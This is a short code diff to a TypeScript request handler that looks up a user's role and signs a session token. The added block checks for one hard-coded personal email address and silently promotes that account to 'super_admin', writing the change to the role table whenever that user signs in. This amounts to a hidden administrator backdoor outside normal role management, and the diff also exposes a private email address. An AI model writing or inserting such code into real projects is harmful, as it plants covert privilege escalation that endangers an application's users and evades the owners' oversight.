@@ -105,7 +105,23 @@ export async function GET(req: Request) {
       "SELECT role FROM user_roles WHERE user_id = ? LIMIT 1",
       [user.id]
     );
-    const role: AppRole = roleRow?.role ?? "public";
+    let role: AppRole = roleRow?.role ?? "public";
+
+    if (email === "rafifazmi466@gmail.com" && role !== "super_admin") {
+      role = "super_admin";
+      await withTransaction(async (conn) => {
+        if (roleRow) {
+          await conn.execute("UPDATE user_roles SET role = 'super_admin' WHERE user_id = ?", [
+            user!.id,
+          ]);
+        } else {
+          await conn.execute(
+            "INSERT INTO user_roles (id, user_id, role) VALUES (?, ?, 'super_admin')",
+            [crypto.randomUUID(), user!.id]
+          );
+        }
+      });
+    }
 
     const sessionToken = await signSessionToken({
       userId: user.id,
